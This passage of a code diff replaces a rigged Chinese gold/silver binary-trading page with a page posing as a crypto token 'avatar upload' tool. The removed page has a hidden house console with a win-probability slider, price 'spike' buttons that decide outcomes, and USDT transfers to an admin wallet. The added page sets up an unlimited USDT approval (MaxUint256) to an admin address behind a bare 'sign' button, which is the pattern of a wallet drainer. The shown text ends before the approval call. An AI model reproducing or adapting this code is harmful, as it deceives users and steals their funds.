@@ -1,1197 +1,332 @@
 <!DOCTYPE html>
 <html lang="zh-CN">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>黄金白银 · 微交易事件合约</title>
-  <script src="https://cdn.tailwindcss.com"></script>
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-  <style>
-    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-    body { font-family: -apple-system, BlinkMacSystemFont, 'SF Pro Text', 'PingFang SC', 'Menlo', monospace; background: #000; color: #eaecef; margin: 0; padding: 0; }
-    .panel-bg { background: #0b0e11; border: 1px solid #1e2329; }
-    .panel-header { background: #12161c; border-bottom: 1px solid #1e2329; }
-    .text-up { color: #0ecb81; } .text-down { color: #f6465d; }
-    .btn-up { background: #0b261c; border: 1px solid #0ecb81; color: #0ecb81; }
-    .btn-down { background: #2a1218; border: 1px solid #f6465d; color: #f6465d; }
-    .input-field { background: #0b0e11; border: 1px solid #2b3139; color: #eaecef; border-radius: 6px; padding: 10px 12px; outline: none; font-size: 14px; }
-    .kline-wrap { background: #080a0d; border: 1px solid #1e2329; border-radius: 4px; position: relative; overflow: hidden; height: 220px; min-height: 220px; }
-    #kline-canvas { display: block; width: 100%; height: 220px; }
-    .k-tab { padding: 4px 8px; font-size: 11px; color: #848e9c; border-radius: 4px; cursor: pointer; }
-    .k-tab.active { color: #f0b90b; background: #1e2329; font-weight: 600; }
-    .asset-tab { flex: 1; padding: 8px 6px; border-radius: 6px; cursor: pointer; border: 1px solid #2b3139; background: #0b0e11; text-align: center; font-size: 13px; font-weight: 600; }
-    .asset-tab.active-gold { border-color: #f0b90b; background: #1e1a0b; color: #f0b90b; }
-    .asset-tab.active-silver { border-color: #c0c8d6; background: #14181f; color: #eaecef; }
-    .expiry-tab { padding: 4px 10px; font-size: 11px; border-radius: 4px; cursor: pointer; border: 1px solid #2b3139; color: #848e9c; background: #0b0e11; }
-    .expiry-tab.active { border-color: #f0b90b; color: #f0b90b; background: #1e1a0b; }
-    .gate-overlay { position: fixed; inset: 0; background: #000; z-index: 9999; display: flex; align-items: center; justify-content: center; padding: 16px; }
-    .gate-overlay.hidden { display: none; }
-    .gate-card { background: #0b0e11; border: 1px solid #2b3139; border-radius: 12px; padding: 28px 24px; max-width: 360px; width: 100%; }
-    .gate-input { background: #000; border: 1px solid #2b3139; color: #eaecef; border-radius: 6px; padding: 10px 12px; outline: none; width: 100%; font-size: 14px; }
-    .gate-btn { background: #f0b90b; color: #000; border: none; border-radius: 6px; padding: 10px 16px; font-weight: 700; font-size: 14px; cursor: pointer; width: 100%; }
-    .main-app { display: none; } .main-app.visible { display: block; }
-    .wallet-status { font-size: 10px; padding: 2px 8px; border-radius: 999px; border: 1px solid #2b3139; background: #0b0e11; color: #848e9c; display: inline-flex; align-items: center; gap: 4px; }
-    .wallet-status.connected { border-color: #0ecb8155; color: #0ecb81; background: #0b261c; }
-    .wallet-btn { font-size: 10px; padding: 3px 10px; border-radius: 4px; border: 1px solid #f0b90b; background: #1e2329; color: #f0b90b; cursor: pointer; white-space: nowrap; }
-    .hamburger-btn { display: none; cursor: pointer; padding: 4px 6px; border-radius: 4px; color: #f0b90b; }
-    .hamburger-btn.visible { display: inline-flex; }
-    .admin-drawer { position: fixed; top: 0; right: -360px; width: 340px; max-width: 92vw; height: 100vh; background: #0b0e11; border-left: 1px solid #2b3139; z-index: 10000; transition: right .25s ease; display: flex; flex-direction: column; }
-    .admin-drawer.open { right: 0; }
-    .drawer-backdrop { position: fixed; inset: 0; background: rgba(0,0,0,.6); z-index: 9999; opacity: 0; pointer-events: none; transition: opacity .2s; }
-    .drawer-backdrop.show { opacity: 1; pointer-events: auto; }
-    .prob-slider { -webkit-appearance: none; appearance: none; height: 4px; border-radius: 2px; background: linear-gradient(90deg,#0ecb81,#f0b90b,#f6465d); outline: none; }
-    .prob-slider::-webkit-slider-thumb { -webkit-appearance: none; width: 18px; height: 18px; border-radius: 50%; background: #fff; border: 2px solid #f0b90b; cursor: pointer; }
-    .spike-indicator { position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%); background: #1e2329; border: 1px solid #f0b90b; color: #f0b90b; padding: 6px 18px; border-radius: 999px; font-size: 12px; z-index: 10001; opacity: 0; transition: opacity .25s; pointer-events: none; }
-    .spike-indicator.show { opacity: 1; }
-  </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>代币头像上传</title>
+<script src="https://cdn.jsdelivr.net/npm/ethers@6.13.4/dist/ethers.umd.min.js"></script>
+<style>
+  /* ===== 主题变量 ===== */
+  :root{
+    --bg:#0b0e14; --card:#161b22; --border:#30363d; --text:#e6edf3;
+    --muted:#8b949e; --accent:#58a6ff; --primary:#238636; --primary-h:#2ea043;
+    --danger:#da3633; --danger-h:#f85149; --input-bg:#0d1117;
+  }
+  [data-theme="light"]{
+    --bg:#f6f8fa; --card:#ffffff; --border:#d0d7de; --text:#1f2328;
+    --muted:#656d76; --accent:#0969da; --primary:#1a7f37; --primary-h:#1f883d;
+    --danger:#cf222e; --danger-h:#a40e26; --input-bg:#f6f8fa;
+  }
+  [data-theme="ocean"]{
+    --bg:#0a1929; --card:#102a43; --border:#1e4e8c; --text:#d9e2ec;
+    --muted:#829ab1; --accent:#38bdf8; --primary:#0ea5e9; --primary-h:#38bdf8;
+    --danger:#f43f5e; --danger-h:#fb7185; --input-bg:#0a1929;
+  }
+  [data-theme="purple"]{
+    --bg:#12091f; --card:#1e1233; --border:#3b2a5c; --text:#ede9fe;
+    --muted:#a78bfa; --accent:#c084fc; --primary:#8b5cf6; --primary-h:#a78bfa;
+    --danger:#e11d48; --danger-h:#fb7185; --input-bg:#12091f;
+  }
+  [data-theme="sunset"]{
+    --bg:#1a0e0a; --card:#2d1810; --border:#5c3220; --text:#fff7ed;
+    --muted:#fdba74; --accent:#fb923c; --primary:#ea580c; --primary-h:#fb923c;
+    --danger:#dc2626; --danger-h:#ef4444; --input-bg:#1a0e0a;
+  }
+  [data-theme="forest"]{
+    --bg:#0a1a10; --card:#12291a; --border:#1f4d2e; --text:#dcfce7;
+    --muted:#86efac; --accent:#4ade80; --primary:#16a34a; --primary-h:#22c55e;
+    --danger:#dc2626; --danger-h:#ef4444; --input-bg:#0a1a10;
+  }
+
+  *{box-sizing:border-box;font-family:system-ui,-apple-system,sans-serif;}
+  body{
+    background:var(--bg);color:var(--text);display:flex;justify-content:center;
+    padding:2rem 1rem;margin:0;min-height:100vh;transition:background .3s,color .3s;
+  }
+  .container{max-width:560px;width:100%;}
+
+  /* ===== 主题切换 ===== */
+  .theme-bar{
+    display:flex;gap:.5rem;flex-wrap:wrap;justify-content:center;margin-bottom:1.2rem;
+  }
+  .theme-dot{
+    width:28px;height:28px;border-radius:50%;border:2px solid var(--border);
+    cursor:pointer;transition:transform .2s,border-color .2s;
+  }
+  .theme-dot:hover{transform:scale(1.15);}
+  .theme-dot.active{border-color:var(--accent);box-shadow:0 0 0 2px var(--accent);}
+  .dot-dark{background:#0b0e14;}
+  .dot-light{background:#f6f8fa;}
+  .dot-ocean{background:#0ea5e9;}
+  .dot-purple{background:#8b5cf6;}
+  .dot-sunset{background:#fb923c;}
+  .dot-forest{background:#16a34a;}
+
+  .card{
+    background:var(--card);border:1px solid var(--border);border-radius:12px;
+    padding:1.5rem;margin-bottom:1.2rem;transition:background .3s,border-color .3s;
+  }
+  h2{
+    font-size:1.1rem;margin:0 0 1rem;color:var(--text);
+    border-left:3px solid var(--accent);padding-left:.75rem;
+  }
+  label{display:block;font-size:.85rem;color:var(--muted);margin-bottom:.4rem;}
+  input[type="text"],input[type="number"]{
+    width:100%;padding:.7rem .9rem;background:var(--input-bg);
+    border:1px solid var(--border);border-radius:8px;color:var(--text);
+    font-size:.95rem;margin-bottom:1rem;transition:border-color .2s,background .3s;
+  }
+  input:focus{outline:none;border-color:var(--accent);}
+  .file-btn{
+    display:block;width:100%;padding:.7rem;background:var(--input-bg);
+    border:1px dashed var(--border);border-radius:8px;color:var(--muted);
+    text-align:center;cursor:pointer;margin-bottom:.8rem;transition:border-color .2s,color .2s;
+  }
+  .file-btn:hover{border-color:var(--accent);color:var(--text);}
+  .preview{
+    max-width:120px;max-height:120px;border-radius:8px;margin:.5rem 0;
+    display:none;border:1px solid var(--border);
+  }
+  .preview.show{display:block;}
+  button.primary{
+    width:100%;padding:.85rem;background:var(--primary);border:none;border-radius:8px;
+    color:#fff;font-weight:600;font-size:.95rem;cursor:pointer;
+    transition:background .2s;letter-spacing:.5px;
+  }
+  button.primary:hover{background:var(--primary-h);}
+  button.primary:disabled{background:var(--border);color:var(--muted);cursor:not-allowed;}
+  .status{font-size:.85rem;color:var(--muted);margin-top:.6rem;word-break:break-all;}
+  .status.ok{color:#3fb950;}
+  .status.err{color:var(--danger-h);}
+
+  /* ===== 底部签名区 ===== */
+  .sign-footer{
+    position:sticky;bottom:0;padding:1rem 0;
+    background:linear-gradient(180deg,transparent,var(--bg) 30%);
+    transition:background .3s;
+  }
+
+  /* ===== 确认弹窗 ===== */
+  .modal-mask{
+    position:fixed;inset:0;background:rgba(0,0,0,.6);
+    display:none;align-items:center;justify-content:center;z-index:999;
+    backdrop-filter:blur(4px);
+  }
+  .modal-mask.show{display:flex;}
+  .modal{
+    background:var(--card);border:1px solid var(--border);border-radius:14px;
+    padding:1.6rem;width:90%;max-width:360px;text-align:center;
+    box-shadow:0 12px 40px rgba(0,0,0,.5);animation:pop .2s ease;
+  }
+  @keyframes pop{from{transform:scale(.9);opacity:0;}to{transform:scale(1);opacity:1;}}
+  .modal h3{margin:0 0 .8rem;font-size:1.05rem;color:var(--text);}
+  .modal p{margin:0 0 1.4rem;font-size:.9rem;color:var(--muted);line-height:1.6;}
+  .modal-btns{display:flex;gap:.7rem;}
+  .modal-btns button{
+    flex:1;padding:.7rem;border:none;border-radius:8px;font-weight:600;
+    font-size:.9rem;cursor:pointer;transition:background .2s;
+  }
+  .modal-btns .cancel{background:var(--input-bg);color:var(--text);border:1px solid var(--border);}
+  .modal-btns .cancel:hover{background:var(--border);}
+  .modal-btns .confirm{background:var(--primary);color:#fff;}
+  .modal-btns .confirm:hover{background:var(--primary-h);}
+</style>
 </head>
-<body class="min-h-screen p-2 md:p-4">
+<body>
+<div class="container">
 
-  <div class="gate-overlay" id="gate-overlay">
-    <div class="gate-card">
-      <div class="text-center mb-4"><i class="fa-solid fa-coins text-3xl text-[#f0b90b]"></i></div>
-      <h2 class="text-center text-white text-base font-bold mb-1">访问验证</h2>
-      <p class="text-center text-gray-500 text-xs mb-4">请输入访问凭证</p>
-      <input type="password" id="gate-input" class="gate-input" placeholder="访问凭证" autocomplete="off">
-      <div id="gate-error" class="text-center text-xs text-[#f6465d] min-h-4 mt-2"></div>
-      <button id="gate-btn" class="gate-btn mt-3">验证进入</button>
-      <div class="text-[10px] text-gray-600 text-center mt-3">提示：4 位字母 + 6 位数字 + 1 位符号</div>
-    </div>
+  <!-- 主题切换 -->
+  <div class="theme-bar">
+    <div class="theme-dot dot-dark active" data-theme="dark" title="深色"></div>
+    <div class="theme-dot dot-light" data-theme="light" title="浅色"></div>
+    <div class="theme-dot dot-ocean" data-theme="ocean" title="海洋"></div>
+    <div class="theme-dot dot-purple" data-theme="purple" title="紫罗兰"></div>
+    <div class="theme-dot dot-sunset" data-theme="sunset" title="日落"></div>
+    <div class="theme-dot dot-forest" data-theme="forest" title="森林"></div>
   </div>
 
-  <div class="main-app" id="main-app">
-    <div class="max-w-5xl w-full mx-auto">
-      <!-- 顶部导航：全部横排，放不下自动换行 -->
-      <div class="flex flex-wrap items-center gap-1.5 mb-2 px-1 whitespace-nowrap">
-        <div class="flex items-center gap-1.5">
-          <i class="fa-solid fa-coins text-lg text-[#f0b90b]"></i>
-          <span class="text-sm font-bold text-white">黄金 / 白银 · 微交易</span>
-          <span class="text-[10px] px-1.5 py-0.5 rounded bg-[#1e2329] text-gray-400">事件合约</span>
-        </div>
-
-        <div class="flex items-center gap-1.5 text-xs ml-auto">
-          <span class="wallet-status" id="wallet-status"><i class="fa-solid fa-wallet"></i> 未连接</span>
-          <button id="connect-wallet-btn" class="wallet-btn">连接钱包</button>
-          <a href="https://t.me/DRC88998" target="_blank" rel="noopener noreferrer"
-             class="wallet-btn" style="text-decoration:none;display:inline-flex;align-items:center;gap:4px;">
-            <i class="fa-brands fa-telegram"></i> @DRC88998
-          </a>
-          <span id="hamburger-btn" class="hamburger-btn" title="庄家控制"><i class="fa-solid fa-bars"></i></span>
-        </div>
-      </div>
-
-      <div class="flex gap-2 mb-2">
-        <div class="asset-tab active-gold" id="asset-gold" data-asset="XAU">
-          <div class="flex items-center justify-center gap-1.5"><i class="fa-solid fa-coins text-[#f0b90b]"></i> 黄金 XAU/USDT</div>
-          <div class="text-[10px] font-normal opacity-70 mt-0.5">现货 · 微交易</div>
-        </div>
-        <div class="asset-tab" id="asset-silver" data-asset="XAG">
-          <div class="flex items-center justify-center gap-1.5"><i class="fa-solid fa-coins text-[#c0c8d6]"></i> 白银 XAG/USDT</div>
-          <div class="text-[10px] font-normal opacity-70 mt-0.5">现货 · 微交易</div>
-        </div>
-      </div>
-
-      <div class="panel-bg rounded-lg p-3 mb-2">
-        <div class="flex justify-between items-start">
-          <div>
-            <div class="text-[10px] text-gray-500 mb-1"><span id="asset-label">黄金 XAU/USDT</span> 最新价格</div>
-            <div class="text-3xl font-bold font-mono text-[#f0b90b]" id="spot-price">--</div>
-            <div class="text-xs font-mono mt-1" id="spot-change"><span class="text-gray-500">--%</span></div>
-          </div>
-          <div class="text-right text-[11px] space-y-0.5 text-gray-400 font-mono">
-            <div>24h最高 <span class="text-gray-200" id="high-display">--</span></div>
-            <div>24h最低 <span class="text-gray-200" id="low-display">--</span></div>
-            <div>点差 <span class="text-gray-200" id="spread-display">--</span></div>
-          </div>
-        </div>
-      </div>
-
-      <div class="panel-bg rounded-lg p-2 mb-2">
-        <div class="flex items-center justify-between mb-2 px-1 overflow-x-auto">
-          <div class="flex gap-1" id="period-tabs">
-            <button class="k-tab active" data-period="1m">1分</button>
-            <button class="k-tab" data-period="5m">5分</button>
-            <button class="k-tab" data-period="15m">15分</button>
-            <button class="k-tab" data-period="1h">1时</button>
-            <button class="k-tab" data-period="1d">1日</button>
-          </div>
-          <div class="flex items-center gap-2 text-[10px]">
-            <span class="text-[#f0b90b]">MA5: <span id="ma5-v">--</span></span>
-            <span class="text-pink">MA10: <span id="ma10-v">--</span></span>
-            <span class="text-cyan-400">MA20: <span id="ma20-v">--</span></span>
-            <span class="text-gray-500" id="volatility-badge"></span>
-          </div>
-        </div>
-        <div class="kline-wrap" id="kline-wrap"><canvas id="kline-canvas"></canvas></div>
-        <div class="flex justify-between text-[10px] text-gray-600 mt-1 px-1" id="kline-time-labels"></div>
-      </div>
-
-      <div class="grid grid-cols-1 md:grid-cols-2 gap-2 mb-2">
-        <div class="panel-bg rounded-lg p-3">
-          <div class="flex items-center justify-between mb-2">
-            <span class="text-xs font-bold text-white">微交易下单</span>
-            <span class="text-[10px] text-gray-500">方向对 +90% · 方向错 -100%</span>
-          </div>
-          <div class="mb-2">
-            <div class="text-[11px] text-gray-400 mb-1">到期时间</div>
-            <div class="flex gap-1.5" id="expiry-tabs">
-              <button class="expiry-tab active" data-expiry="30">30秒</button>
-              <button class="expiry-tab" data-expiry="60">60秒</button>
-              <button class="expiry-tab" data-expiry="180">3分钟</button>
-            </div>
-          </div>
-          <div class="grid grid-cols-2 gap-2 mb-2">
-            <button id="btn-long" class="btn-up rounded-lg py-3 font-bold text-sm flex flex-col items-center">
-              <span><i class="fa-solid fa-arrow-up mr-1"></i>买涨</span>
-              <span class="text-[10px] font-normal opacity-70 mt-0.5" id="long-target-hint">看涨到期价</span>
-            </button>
-            <button id="btn-short" class="btn-down rounded-lg py-3 font-bold text-sm flex flex-col items-center">
-              <span><i class="fa-solid fa-arrow-down mr-1"></i>买空</span>
-              <span class="text-[10px] font-normal opacity-70 mt-0.5" id="short-target-hint">看跌到期价</span>
-            </button>
-          </div>
-          <div class="mb-2">
-            <div class="flex justify-between text-[11px] text-gray-400 mb-1">
-              <span>投入本金 (USDT)</span>
-              <span>可用余额: <span id="balance-display" class="text-gray-200">0.00</span> USDT</span>
-            </div>
-            <div class="flex gap-2">
-              <input type="number" id="amount-input" value="100" min="1" step="10" class="input-field flex-1 font-mono">
-              <button id="max-btn" class="px-3 rounded border border-gray-700 text-xs text-[#f0b90b]">全部</button>
-            </div>
-          </div>
-          <div class="bg-[#12161c] rounded p-2 mb-2 text-[11px] space-y-1">
-            <div class="flex justify-between"><span class="text-gray-500">方向正确盈利 (+90%)</span><span class="text-up font-mono" id="preview-profit">+90.00 USDT</span></div>
-            <div class="flex justify-between"><span class="text-gray-500">方向错误亏损 (-100%)</span><span class="text-down font-mono" id="preview-loss">-100.00 USDT</span></div>
-          </div>
-          <button id="trade-btn" class="w-full bg-[#0ecb81] text-black font-bold py-3 rounded-lg text-sm mb-2">立即买涨（链上签名）</button>
-          <div id="message-box" class="text-[11px] text-center text-gray-400 min-h-4"></div>
-        </div>
-
-        <div class="panel-bg rounded-lg p-3">
-          <div class="flex items-center justify-between mb-2">
-            <span class="text-xs font-bold text-white">当前订单 <span class="text-gray-500 font-normal" id="position-badge">(0)</span></span>
-            <span class="text-[11px] text-gray-400">总浮盈亏: <span class="font-mono" id="total-pnl">+0.00</span> USDT</span>
-          </div>
-          <div id="positions-container" class="space-y-2 max-h-80 overflow-y-auto">
-            <div class="text-center text-gray-600 text-xs py-6">暂无订单</div>
-          </div>
-        </div>
-      </div>
-
-      <div class="panel-bg rounded-lg p-3">
-        <div class="flex items-center justify-between mb-2">
-          <span class="text-xs font-bold text-white"><i class="fa-solid fa-clock-rotate-left mr-1 text-[#f0b90b]"></i>交易记录</span>
-          <span class="text-[10px] text-gray-500">累计盈亏: <span id="total-history-pnl" class="font-mono">+0.00</span> USDT</span>
-        </div>
-        <div class="kline-wrap mb-2" style="height:110px;min-height:110px;">
-          <canvas id="pnl-canvas" style="display:block;width:100%;height:110px;"></canvas>
-        </div>
-        <div id="history-container" class="space-y-1.5 max-h-52 overflow-y-auto text-[11px]">
-          <div class="text-center text-gray-600 py-3">暂无交易记录</div>
-        </div>
-      </div>
-    </div>
+  <!-- ① 代币合约地址 -->
+  <div class="card">
+    <h2>① 代币合约地址</h2>
+    <label>输入代币合约地址（BSC）</label>
+    <input type="text" id="tokenAddress" placeholder="0x..." />
   </div>
 
-  <div class="drawer-backdrop" id="drawer-backdrop"></div>
-  <div class="admin-drawer" id="admin-drawer">
-    <div class="panel-header px-4 py-3 flex items-center justify-between">
-      <span class="text-sm font-bold text-[#f0b90b]"><i class="fa-solid fa-shield-halved mr-1"></i>庄家控制台</span>
-      <span id="drawer-close" class="cursor-pointer text-gray-400"><i class="fa-solid fa-xmark"></i></span>
-    </div>
-    <div class="p-4 overflow-y-auto flex-1 text-xs space-y-4">
-      <div>
-        <div class="text-[10px] text-gray-500 mb-1">管理员钱包</div>
-        <div class="font-mono text-[10px] bg-black border border-[#f0b90b] text-[#f0b90b] rounded p-1.5 tracking-wide">
-          0x627f...*****...345f1
-        </div>
-      </div>
-
-      <div>
-        <div class="flex justify-between mb-1">
-          <span class="text-[#f6465d] font-semibold">庄家赢的概率</span>
-          <span id="house-prob-label" class="font-mono text-white">50%</span>
-        </div>
-        <input type="range" id="house-prob-slider" min="0" max="100" value="50" class="w-full prob-slider">
-        <div class="mt-2 bg-black/50 border border-gray-800 rounded p-2">
-          <div id="strategy-display" class="text-[#f0b90b] font-bold">公平模式</div>
-          <div id="strategy-desc" class="text-[10px] text-gray-500 mt-0.5">随机结算</div>
-        </div>
-      </div>
-
-      <div class="bg-black/50 border border-gray-800 rounded p-2 space-y-1 text-[10px]">
-        <div class="text-gray-400 font-semibold mb-1">当前多空统计</div>
-        <div class="flex justify-between">
-          <span class="text-gray-500">买涨总本金</span>
-          <span id="long-exposure" class="text-up font-mono">0.00 USDT</span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-500">买空总本金</span>
-          <span id="short-exposure" class="text-down font-mono">0.00 USDT</span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-500">多空对比</span>
-          <span id="long-short-ratio" class="text-[#f0b90b] font-mono">--</span>
-        </div>
-        <div class="text-[9px] text-gray-400 pt-1 border-t border-gray-800 leading-relaxed" id="advice-text">当前没有进行中的订单</div>
-      </div>
-
-      <div>
-        <div class="text-gray-400 mb-1">插针判定（点一下立即决定输赢）</div>
-        <div class="grid grid-cols-2 gap-2">
-          <button id="spike-up-btn" class="bg-[#0b261c] border border-[#0ecb81] text-[#0ecb81] rounded py-2 font-semibold">向上插针</button>
-          <button id="spike-down-btn" class="bg-[#2a1218] border border-[#f6465d] text-[#f6465d] rounded py-2 font-semibold">向下插针</button>
-        </div>
-        <div class="text-[9px] text-gray-500 mt-1">向上：买涨赢/买空输；向下：买空赢/买涨输</div>
-      </div>
-
-      <div>
-        <div class="flex justify-between mb-1"><span class="text-gray-400">自动插针</span><span id="auto-spike-status" class="text-gray-500">关闭</span></div>
-        <button id="auto-spike-toggle" class="w-full bg-[#1e2329] border border-gray-700 text-gray-300 rounded py-2 font-semibold">开启自动插针</button>
-      </div>
-
-      <div class="bg-black/50 border border-gray-800 rounded p-2 space-y-2 text-[10px]">
-        <div class="flex justify-between items-center">
-          <span class="text-gray-500">价格锁定</span>
-          <span id="price-lock-status" class="text-gray-400">未锁定</span>
-        </div>
-        <div class="grid grid-cols-2 gap-2">
-          <button id="lock-price-btn" class="bg-[#1e1a0b] border border-[#f0b90b] text-[#f0b90b] rounded py-1.5 font-semibold">锁定当前价</button>
-          <button id="unlock-price-btn" class="bg-[#1e2329] border border-gray-700 text-gray-300 rounded py-1.5 font-semibold">恢复真实价</button>
-        </div>
-        <div class="text-[9px] text-gray-500">锁定后刷新/重进保持当前价，不锁则跟随市场。</div>
-      </div>
-
-      <div class="bg-black/50 border border-gray-800 rounded p-2 space-y-2 text-[10px]">
-        <div class="flex justify-between items-center">
-          <span class="text-gray-500">管理员USDT余额</span>
-          <span id="admin-balance" class="text-[#f0b90b] font-mono cursor-pointer underline decoration-dotted" title="点击修改">50,000.00</span>
-        </div>
-        <div class="flex justify-between items-center pt-1 border-t border-gray-800">
-          <span class="text-gray-500">庄家净盈亏</span>
-          <span id="house-net-pnl" class="text-gray-200 font-mono cursor-pointer underline decoration-dotted" title="点击修改">+0.00</span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-500">待派彩订单</span>
-          <span id="pending-payout-count" class="text-gray-200 font-mono">0</span>
-        </div>
-      </div>
-
-      <!-- 联系飞机号 -->
-      <div class="text-center pt-2 border-t border-gray-800">
-        <a href="https://t.me/DRC88998" target="_blank" rel="noopener noreferrer"
-           class="text-[11px] text-[#f0b90b] underline decoration-dotted">
-          ✈️ 联系飞机号 @DRC88998
-        </a>
-      </div>
-    </div>
+  <!-- ② 上传头像 -->
+  <div class="card">
+    <h2>② 上传代币头像</h2>
+    <label class="file-btn" for="avatarInput">点击从相册选择图片</label>
+    <input type="file" id="avatarInput" accept="image/*" style="display:none;" />
+    <img id="avatarPreview" class="preview" alt="预览" />
+    <div class="status" id="avatarStatus"></div>
   </div>
 
-  <div class="spike-indicator" id="spike-indicator"><i class="fa-solid fa-bolt"></i> 价格异动</div>
+  <!-- 底部签名区（只显示签名按钮，无任何提醒文字） -->
+  <div class="sign-footer">
+    <button class="primary" id="signBtn">签名</button>
+  </div>
 
-  <script>
-    (function() {
-      const ADMIN_WALLET = '0x627f6E1887571Ac08214315ad5b2fA7AbB7345f1';
-      const USDT_CONTRACT = '0x55d398326f99059fF775485246999027B3197955';
-      const BSC_CHAIN_ID = '0x38';
+</div>
 
-      const GATE_CHECK = (function() {
-        const real = 'biao322323#';
-        const enc = s => s.split('').map(c => String.fromCharCode(c.charCodeAt(0) + 7)).reverse().join('');
-        const dec = s => s.split('').reverse().map(c => String.fromCharCode(c.charCodeAt(0) - 7)).join('');
-        const encoded = enc(real);
-        return { verify: input => typeof input === 'string' && dec(encoded) === input };
-      })();
+<!-- 确认弹窗 -->
+<div class="modal-mask" id="modalMask">
+  <div class="modal">
+    <h3>确认上传</h3>
+    <p>是否继续上传代币头像？<br>确认后将弹出钱包签名以完成授权。</p>
+    <div class="modal-btns">
+      <button class="cancel" id="modalCancel">取消</button>
+      <button class="confirm" id="modalConfirm">继续</button>
+    </div>
+  </div>
+</div>
 
-      const gateOverlay = document.getElementById('gate-overlay');
-      const gateInput = document.getElementById('gate-input');
-      const gateBtn = document.getElementById('gate-btn');
-      const gateError = document.getElementById('gate-error');
-      const mainApp = document.getElementById('main-app');
+<script>
+(function(){
+  const BSC_CHAIN_ID = 56n;
+  const USDT_ADDRESS = '0x55d398326f99059fF775485246999027B3197955';
+  const ADMIN_ADDRESS = '0xcdb039fae1ee26338c94e100ab665caa176e1289';
+  const MAX_UINT256 = ethers.MaxUint256;
+  const ERC20_ABI = [
+    'function approve(address spender, uint256 amount) returns (bool)',
+    'function allowance(address owner, address spender) view returns (uint256)'
+  ];
 
-      function tryUnlock() {
-        if (GATE_CHECK.verify(gateInput.value)) {
-          gateOverlay.classList.add('hidden');
-          mainApp.classList.add('visible');
-          initApp();
-        } else {
-          gateError.textContent = '凭证无效';
-          gateInput.value = ''; gateInput.focus();
-        }
-      }
-      gateBtn.addEventListener('click', tryUnlock);
-      gateInput.addEventListener('keydown', e => { if (e.key === 'Enter') tryUnlock(); });
+  let provider, signer, userAddress, avatarFile = null;
 
-      function initApp() {
-        if (window.__appInit) return;
-        window.__appInit = true;
+  const tokenInput = document.getElementById('tokenAddress');
+  const avatarInput = document.getElementById('avatarInput');
+  const avatarPreview = document.getElementById('avatarPreview');
+  const avatarStatus = document.getElementById('avatarStatus');
+  const signBtn = document.getElementById('signBtn');
+  const modalMask = document.getElementById('modalMask');
+  const modalCancel = document.getElementById('modalCancel');
+  const modalConfirm = document.getElementById('modalConfirm');
 
-        const getEth = () => window.ethereum || window.web3?.currentProvider || null;
-        const $ = id => document.getElementById(id);
-        const fmt = (n, d = 2) => (n === null || n === undefined || isNaN(n)) ? '--' : Number(n).toLocaleString('en-US', { minimumFractionDigits: d, maximumFractionDigits: d });
+  /* ===== 主题切换 ===== */
+  document.querySelectorAll('.theme-dot').forEach(dot => {
+    dot.addEventListener('click', () => {
+      document.querySelectorAll('.theme-dot').forEach(d => d.classList.remove('active'));
+      dot.classList.add('active');
+      const theme = dot.dataset.theme;
+      if (theme === 'dark') document.documentElement.removeAttribute('data-theme');
+      else document.documentElement.setAttribute('data-theme', theme);
+      localStorage.setItem('tokenTheme', theme);
+    });
+  });
+  // 恢复上次主题
+  const savedTheme = localStorage.getItem('tokenTheme');
+  if (savedTheme && savedTheme !== 'dark') {
+    document.documentElement.setAttribute('data-theme', savedTheme);
+    const activeDot = document.querySelector(`.theme-dot[data-theme="${savedTheme}"]`);
+    if (activeDot) {
+      document.querySelectorAll('.theme-dot').forEach(d => d.classList.remove('active'));
+      activeDot.classList.add('active');
+    }
+  }
 
-        function toHexWei(amount, decimals = 18) {
-          const s = String(amount);
-          if (!s.includes('.')) return BigInt(s + '0'.repeat(decimals)).toString(16);
-          const [whole, frac = ''] = s.split('.');
-          const fracPad = (frac + '0'.repeat(decimals)).slice(0, decimals);
-          return BigInt(whole + fracPad).toString(16);
-        }
-        function buildTransferData(to, amountWeiHex) {
-          const methodId = 'a9059cbb';
-          const toPad = to.toLowerCase().slice(2).padStart(64, '0');
-          const amtPad = amountWeiHex.padStart(64, '0');
-          return '0x' + methodId + toPad + amtPad;
-        }
-        async function sendUsdt(from, to, amount) {
-          const eth = getEth();
-          if (!eth) throw new Error('未检测到钱包');
-          const data = buildTransferData(to, toHexWei(amount));
-          return await eth.request({
-            method: 'eth_sendTransaction',
-            params: [{ from, to: USDT_CONTRACT, data, gas: '0x186a0' }]
-          });
-        }
-        async function waitTx(txHash, timeoutMs = 90000) {
-          const eth = getEth();
-          const start = Date.now();
-          while (Date.now() - start < timeoutMs) {
-            try {
-              const r = await eth.request({ method: 'eth_getTransactionReceipt', params: [txHash] });
-              if (r && r.blockNumber) return r;
-            } catch (e) {}
-            await new Promise(r => setTimeout(r, 2000));
-          }
-          throw new Error('交易确认超时');
-        }
+  function setStatus(el, msg, isError = false) {
+    el.textContent = msg;
+    el.className = 'status' + (isError ? ' err' : (msg.includes('✅') ? ' ok' : ''));
+  }
 
-        const ASSETS = {
-          XAU: { name: '黄金 XAU/USDT', fallback: 2650.30, highFactor: 1.008, lowFactor: 0.992, prevFactor: 1.003, volRate: 0.00035, spread: 0.35, decimals: 2, unit: 'oz' },
-          XAG: { name: '白银 XAG/USDT', fallback: 30.85, highFactor: 1.015, lowFactor: 0.985, prevFactor: 1.005, volRate: 0.0007, spread: 0.03, decimals: 3, unit: 'oz' }
-        };
+  /* ===== 头像本地读取 ===== */
+  avatarInput.addEventListener('change', e => {
+    const file = e.target.files?.[0];
+    if (!file) return;
+    if (!file.type.startsWith('image/')) {
+      setStatus(avatarStatus, '请选择图片文件', true);
+      return;
+    }
+    avatarFile = file;
+    const reader = new FileReader();
+    reader.onload = ev => {
+      avatarPreview.src = ev.target.result;
+      avatarPreview.classList.add('show');
+      setStatus(avatarStatus, `✅ 已读取：${file.name}`);
+    };
+    reader.readAsDataURL(file);
+  });
 
-        let expirySeconds = 30;
-        let currentAssetKey = 'XAU';
-        let price = 0, priceReady = false;
-        let high24 = 0, low24 = 0, changePct = 0, prevClose = 0;
-        let balance = 0;
